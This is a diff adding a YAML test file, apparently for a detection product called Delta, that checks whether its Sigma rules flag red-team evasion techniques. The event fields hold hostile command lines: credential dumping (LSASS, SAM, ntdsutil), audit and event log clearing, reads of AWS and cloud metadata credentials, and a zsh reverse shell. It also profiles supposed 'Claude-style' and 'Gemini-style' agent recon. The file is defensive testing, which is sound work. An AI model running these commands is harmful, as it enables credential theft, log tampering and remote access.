@@ -1,0 +1,228 @@
+# Delta Adversarial Evasion & Anti-Bypass Benchmark
+# Every test case simulates a real red-team evasion technique (binary renaming via
+# OriginalFileName, hex-vs-decimal EventLog parsing, cmd /q /c, .NET ClearLog,
+# auditpol blinding, VSS SAM extraction, cross-channel Gemini/Claude/Windows Agentic
+# execution) and asserts that Delta's compiled feeds/sigma/ catches it.
+
+cases:
+  # --- 1. Binary Renaming Defeated by PE OriginalFileName (Compiled KB + Behavioral) ---
+  - id: renamed_godpotato_pe
+    name: Renamed GodPotato (svc_helper.exe) caught via OriginalFileName prefix
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Users\Public\svc_helper.exe'
+      OriginalFileName: 'GodPotato-NET4.exe'
+      CommandLine: 'svc_helper.exe -cmd "cmd /c whoami"'
+
+  - id: renamed_mimikatz_pe
+    name: Renamed Mimikatz (svchost_upd.exe) caught via OriginalFileName
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\ProgramData\svchost_upd.exe'
+      OriginalFileName: 'mimikatz.exe'
+      CommandLine: 'svchost_upd.exe exit'
+
+  - id: renamed_winscp_pe
+    name: Renamed WinSCP (sync64.exe) exfiltration caught via OriginalFileName
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Windows\Temp\sync64.exe'
+      OriginalFileName: 'WinSCP.exe'
+      CommandLine: 'sync64.exe /script=C:\Temp\up.txt'
+
+  - id: renamed_sliver_pe
+    name: Renamed Sliver client/server caught via OriginalFileName
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\ProgramData\updater.exe'
+      OriginalFileName: 'sliver-client.exe'
+      CommandLine: 'updater.exe'
+
+  - id: renamed_ntdsutil_ifm
+    name: Renamed ntdsutil.exe (bak.exe) IFM dump caught via OriginalFileName
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Windows\Temp\bak.exe'
+      OriginalFileName: 'ntdsutil.exe'
+      CommandLine: 'bak.exe "ac i ntds" ifm "create full C:\Temp\dump" q q'
+
+  - id: renamed_rundll32_comsvcs_ordinal
+    name: Renamed rundll32.exe comsvcs.dll #24 ordinal LSASS dump
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Users\Public\loader.exe'
+      OriginalFileName: 'RUNDLL32.EXE'
+      CommandLine: 'loader.exe C:\Windows\System32\comsvcs.dll,#24 684 C:\Temp\out.bin full'
+
+  - id: renamed_reg_export_sam
+    name: Renamed reg.exe using export (not save) on HKLM\SAM
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Temp\r.exe'
+      OriginalFileName: 'reg.exe'
+      CommandLine: 'r.exe export HKLM\SAM C:\Temp\s.reg /y'
+
+  - id: vss_copy_sam_hive
+    name: Shadow copy extraction of config\SAM (not ntds.dit)
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\System32\config\SAM C:\Temp\sam.bak'
+
+  # --- 2. EventLog & Audit Policy Anti-Evasion ---
+  - id: dotnet_eventlog_clear_bypass
+    name: PowerShell .NET EventLogSession.ClearLog() bypassing Clear-EventLog
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Users\Public\ps.exe'
+      OriginalFileName: 'PowerShell.EXE'
+      CommandLine: 'ps.exe -c "(New-Object System.Diagnostics.Eventing.Reader.EventLogSession).ClearLog(''Security'')"'
+
+  - id: auditpol_clear_blinding
+    name: Renamed auditpol.exe blinding Windows Security auditing (/clear)
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Temp\ap.exe'
+      OriginalFileName: 'auditpol.exe'
+      CommandLine: 'ap.exe /clear /y'
+
+  - id: auditpol_disable_subcategory
+    name: auditpol disabling Directory Service Changes success & failure auditing
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Windows\System32\auditpol.exe'
+      OriginalFileName: 'auditpol.exe'
+      CommandLine: 'auditpol.exe /set /subcategory:"Directory Service Changes" /success:disable /failure:disable'
+
+  # --- 3. SIEM Hex vs Decimal EventLog Normalization ---
+  - id: dcsync_decimal_accessmask
+    name: DCSync 4662 with SIEM-parsed decimal AccessMask 256 (not 0x100)
+    bucket: windows/security
+    event:
+      EventID: 4662
+      AccessMask: 256
+      SubjectUserName: 'svc_compromised'
+      Properties: '%%7688 {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2}'
+
+  - id: asrep_decimal_enc_status
+    name: AS-REP Roasting 4768 with decimal TicketEncryptionType 23 & Status 0
+    bucket: windows/security
+    event:
+      EventID: 4768
+      TargetUserName: 'svc_old'
+      PreAuthType: 0
+      TicketEncryptionType: 23
+      Status: 0
+
+  - id: pth_string_logontype
+    name: Pass-the-Hash 4624 with string LogonType "9"
+    bucket: windows/security
+    event:
+      EventID: 4624
+      LogonType: '9'
+      LogonProcessName: 'seclogo '
+      AuthenticationPackageName: 'Negotiate'
+
+  - id: adcs_esc1_sid_impersonation
+    name: ADCS ESC1 certificate request with strong-mapping SID SAN
+    bucket: windows/security
+    event:
+      EventID: 4886
+      Requester: 'CORP\WORKSTATION01$'
+      Attributes: 'CertificateTemplate:UserAuth\nSAN:url=tag:microsoft.com,2022-09-14:sid:S-1-5-21-1000-500'
+
+  - id: default_dc_gpo_tamper
+    name: Default Domain Controllers Policy GPO extension tampering (5136 Value Added)
+    bucket: windows/security
+    event:
+      EventID: 5136
+      OperationType: 'Value Added'
+      SubjectUserName: 'rogue_da'
+      ObjectDN: 'CN={6AC1786C-016F-11D2-945F-00C04FB984F9},CN=Policies,CN=System,DC=corp,DC=local'
+      ObjectClass: 'groupPolicyContainer'
+      AttributeLDAPDisplayName: 'gPCMachineExtensionNames'
+
+  # --- 4. Lateral Movement Evasion ---
+  - id: smbexec_quiet_cmd_service
+    name: System 7045 lateral service using cmd.exe /q /c evasion
+    bucket: windows/system
+    event:
+      EventID: 7045
+      ServiceName: 'SvcTmp'
+      ImagePath: 'cmd.exe /q /c whoami > C:\Windows\Temp\out.txt'
+
+  - id: rundll32_remote_service
+    name: System 7045 lateral service launching rundll32 payload
+    bucket: windows/system
+    event:
+      EventID: 7045
+      ServiceName: 'NetUpdate'
+      ImagePath: 'C:\Windows\System32\rundll32.exe C:\Windows\Temp\beacon.dll,Start'
+
+  - id: renamed_wmic_remote_ps
+    name: Renamed wmic.exe remote process call create launching PowerShell
+    bucket: windows/process_creation
+    event:
+      Image: 'C:\Temp\w.exe'
+      OriginalFileName: 'wmic.exe'
+      CommandLine: 'w.exe /node:10.0.1.20 process call create "powershell -nop -w hidden -enc JABjAA=="'
+
+  # --- 5. Cross-Channel LLM / AI Agent Stylometry (Claude / Gemini / GPT / Windows) ---
+  - id: claude_ssh_packed_recon
+    name: Claude-style packed echo banner + hygiene + recon over SSH (non-Web parent)
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/bin/sshd
+      Image: /bin/bash
+      CommandLine: 'bash -c ''echo "=== ID ==="; id; whoami; cat /etc/passwd | sed -n "1,25p" 2>/dev/null || true'''
+
+  - id: gemini_ssh_heredoc_imds
+    name: Gemini-style python3 - << 'EOF' IMDS query over SSH (non-Web parent)
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/bin/sshd
+      Image: /bin/bash
+      CommandLine: 'bash -c "python3 - << ''EOF''\nimport urllib.request; print(urllib.request.urlopen(''http://169.254.169.254/latest/meta-data/iam/security-credentials/'').read())\nEOF"'
+
+  - id: gemini_tmp_py_aws_creds
+    name: Gemini-style cat << 'EOF' > /tmp/check.py reading AWS credentials over SSH
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/bin/sshd
+      Image: /bin/bash
+      CommandLine: 'bash -c "cat << ''EOF'' > /tmp/check.py\nprint(open(''/root/.aws/credentials'').read())\nEOF\npython3 /tmp/check.py"'
+
+  - id: win_iis_encoded_powershell
+    name: Windows IIS w3wp.exe spawning PowerShell -EncodedCommand (ARTEX/LLM)
+    bucket: windows/process_creation
+    event:
+      ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      OriginalFileName: 'PowerShell.EXE'
+      CommandLine: 'powershell.exe -NoProfile -NonInteractive -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIABPAEsARQBOAEM='
+
+  - id: win_agentic_adsisearcher_packed
+    name: Windows cross-channel PowerShell Write-Host === + ConvertTo-Json + [adsisearcher]
+    bucket: windows/process_creation
+    event:
+      ParentImage: 'C:\Windows\System32\wsmprovhost.exe'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      OriginalFileName: 'PowerShell.EXE'
+      CommandLine: 'powershell.exe -c "Write-Host ''=== AD ===''; ([adsisearcher]''(adminCount=1)'').FindAll() | Select -First 20 | ConvertTo-Json"'
+
+  - id: win_gemini_tmp_ps1_ad
+    name: Windows Gemini-style temp .ps1 staging with DirectorySearcher over WinRM
+    bucket: windows/process_creation
+    event:
+      ParentImage: 'C:\Windows\System32\wsmprovhost.exe'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -c "Set-Content C:\Users\Public\ad_enum.ps1 ''New-Object System.DirectoryServices.DirectorySearcher''; C:\Users\Public\ad_enum.ps1"'
+
+  # --- 6. Linux Reverse Shell & Container Escape ---
+  - id: linux_zsh_ztcp_revshell
+    name: Zsh built-in ztcp reverse shell (no /dev/tcp or nc)
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/sbin/php-fpm8.4
+      Image: /bin/zsh
+      CommandLine: 'zsh -c "zmodload zsh/net/tcp && ztcp 10.0.0.5 4444 && zsh >&$REPLY 2>&$REPLY 0>&$REPLY"'
